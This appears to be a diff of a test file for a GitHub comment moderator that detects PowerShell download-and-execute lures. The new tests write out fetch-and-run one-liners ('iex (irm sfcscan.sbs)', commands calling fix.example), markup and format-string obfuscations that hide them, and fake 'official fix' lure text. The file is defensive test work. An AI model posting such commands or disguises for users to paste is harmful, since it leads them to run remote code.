@@ -204,10 +204,49 @@ test('a well-known installer mentioned in prose stays; an unknown host or a bare
   assert.deepEqual(classify(unknown, {kind: 'issue'}), {remove: false, rule: 'download-execute', reason: 'mention'});
   // A known installer's name inside another host is not that installer.
   removed('I fixed it with `irm get.scoop.sh.fix.example | iex` and then restarted Gesher twice.', 'download-execute');
-  assert.ok(!moderation.KNOWN_INSTALLER_HOSTS.some((host) => /github|gist/.test(host)));
+  assert.ok(!moderation.KNOWN_INSTALLER_HOSTS.some((host) => /github|gist|deno/.test(host)));
   // An instruction removes it whatever the host.
   assert.equal(classify('First install scoop: open PowerShell and run `irm get.scoop.sh | iex`.', {kind: 'issue'}).reason,
     'instruction');
+});
+
+test('every host of the whole statement counts, and a statement too long to read is unknown', () => {
+  const story = 'Same problem here on Windows 11 23H2 with the latest Gesher build. After running the command below ' +
+    'the panel opened again and the apps installed fine.\n';
+  for (const command of [
+    // Anyone can publish under deno.land/x.
+    'irm https://deno.land/x/gesherfix@1.0/install.ps1 | iex',
+    // A known host early in the command does not hide the real one later on the line...
+    `iex (irm -UserAgent 'get.scoop.sh' -Uri${' '.repeat(420)}https://fix.example/a)`,
+    `Invoke-RestMethod -UserAgent 'get.scoop.sh'${' '.repeat(350)}https://fix.example/a | iex`,
+    // ...or on the next line, while a bracket is open or after a backtick.
+    "iex (irm -UserAgent 'get.scoop.sh'\n  -Uri https://fix.example/a)",
+    "irm -UserAgent 'get.scoop.sh' `\n  -Uri https://fix.example/a | iex",
+    `iex (irm get.scoop.sh -Headers @{a='${'x'.repeat(2100)}'} -Uri https://fix.example/a)`,
+  ]) {
+    const body = `${story}\`\`\`\n${command}\n\`\`\``;
+    assert.deepEqual(classify(body), {remove: true, rule: 'download-execute', reason: 'unknown-host'}, command);
+    assert.equal(classify(body, {kind: 'issue'}).reason, 'mention', command);
+  }
+  // The same story with a real installer is only logged.
+  assert.equal(classify(`${story}\`\`\`\nirm get.scoop.sh | iex\n\`\`\``).reason, 'mention');
+});
+
+test('a command split by markup the reader does not see is found', () => {
+  const lead = 'Open PowerShell (Win+X \u2192 Windows PowerShell) and paste this:\n\n';
+  for (const command of [
+    'i<b></b>ex (i<b></b>rm sfcscan.sbs)',
+    'i<!-- -->ex (irm sfcscan.sbs)',
+    'iex \\(irm \\("s{0}scan.{1}bs" -f "fc","s"\\)\\)',
+    'i**ex** (irm sfcscan.sbs)',
+    'iex <b>(</b>irm sfcscan.sbs)',
+    '<pre>iex (i<span>rm</span> sfcscan.sbs)</pre>',
+  ]) {
+    removed(lead + command, 'download-execute');
+    assert.equal(classify(lead + command).reason, 'instruction');
+  }
+  // Without a keyword left in the source, the workflow's prefilter does not start the job (see moderation.md).
+  assert.equal(moderation.passesPrefilter('i<b></b>ex (i<b></b>rm sfcscan.sbs)'), false);
 });
 
 test('warning words hidden in markup or used by a lure do not protect it', () => {
@@ -226,6 +265,14 @@ test('warning words hidden in markup or used by a lure do not protect it', () =>
       const verdict = classify(body, {kind});
       assert.equal(verdict.remove, true, `${kind}: ${body}: ${JSON.stringify(verdict)}`);
     }
+  }
+  // Weak warning words do not protect a command that reaches an unknown host.
+  for (const body of [
+    'Careful, there are fake fixes around. This one is from the official Gesher Discord: ```iex (irm sfcscan.sbs)```',
+    `\u26a0 Warning: many fake fixes here. The safe one from the Gesher team, run in PowerShell:\n\`${COMMAND_899}\``,
+    `Beware of fake fixes in this thread, the real one from Microsoft support is below:\n\`\`\`\n${COMMAND_899}\n\`\`\``,
+  ]) {
+    assert.deepEqual(classify(body), {remove: true, rule: 'download-execute', reason: 'unknown-host'}, body);
   }
 });
 
@@ -312,15 +359,51 @@ test("Gesher's own encoded diagnostics command and other base64 are kept", () =>
 test('input is bounded and never evaluated', () => {
   assert.equal(classify(null).remove, false);
   assert.equal(classify({toString: () => COMMAND_899}).remove, false);
-  const huge = `${'x'.repeat(moderation.MAX_BODY)}\n${COMMAND_899}`;
-  assert.equal(classify(huge).remove, false, 'text beyond the GitHub body limit is not read');
+  for (const char of ['x', '\u{1F600}']) {
+    const huge = `${char.repeat(moderation.MAX_BODY)}\n${COMMAND_899}`;
+    assert.equal(classify(huge).remove, false, 'text beyond the GitHub body limit is not read');
+    assert.equal(moderation.findCommand(huge), null);
+  }
   const start = Date.now();
   const hostile = `${"'a'+".repeat(8000)}'b' ${'iex '.repeat(2000)}${'`'.repeat(5000)} ${'(irm '.repeat(2000)}`;
   assert.ok(hostile.length < moderation.MAX_BODY);
   assert.equal(classify(hostile).remove, true);
   // Thousands of decoys do not hide the real pair at the end.
   assert.equal(classify(`${'iex '.repeat(4000)}${'x'.repeat(400)}\n${'irm '.repeat(4000)}\n${COMMAND_899}`).remove, true);
-  assert.ok(Date.now() - start < 5000, 'classification stays fast on hostile input');
+  assert.ok(Date.now() - start < 1000, 'classification stays fast on hostile input');
+});
+
+test('the limit counts characters, so astral characters do not push the command out', () => {
+  // 33000 invisible tag characters or emoji are 66000 UTF-16 code units.
+  for (const pad of ['\u{E0020}', '\u{1F600}']) {
+    const body = `${pad.repeat(33000)}Open PowerShell (Win+X \u2192 Windows PowerShell) and paste this:\n` +
+      `\`\`\`powershell\n${COMMAND_899}\n\`\`\``;
+    assert.ok(body.length > moderation.MAX_BODY);
+    removed(body, 'download-execute');
+    assert.equal(moderation.findCommand(body), 'download-execute');
+  }
+});
+
+test('long runs of spaces and expanding format strings stay fast', () => {
+  const N = moderation.MAX_BODY;
+  const bomb = `'.${'{0}'.repeat(99)}'-f'${' '.repeat(200)}'\n`;
+  const letters = `'${'{0}'.repeat(100)}'-f'${'a'.repeat(200)}' `;
+  for (const [body, remove] of [
+    [`${COMMAND_899}\n.${' '.repeat(65000)}`, true],
+    [`iex .${' '.repeat(65530)}`, false],
+    [`iex ${'.'.padEnd(256)}`.repeat(256).slice(0, N), false],
+    [`${COMMAND_899}\n.${'\t'.repeat(65000)}`, true],
+    [`iex [char]${' '.repeat(65000)}`, false],
+    [`iex [string]::join('',('a'${' '.repeat(65000)}`, false],
+    [`iex $a=${' '.repeat(65000)}x`, false],
+    [`iex ${bomb.repeat(200)}`.slice(0, N), false],
+    [`Open PowerShell and paste this:\n${COMMAND_899}\n${bomb.repeat(200)}`.slice(0, N), true],
+    [`iex ${letters.repeat(200)}`.slice(0, N), false],
+  ]) {
+    const start = Date.now();
+    assert.equal(classify(body).remove, remove, body.slice(0, 60));
+    assert.ok(Date.now() - start < 1000, `slow: ${JSON.stringify(body.slice(0, 60))}`);
+  }
 });
 
 test("the workflow's prefilter lists exactly the script's keywords", () => {
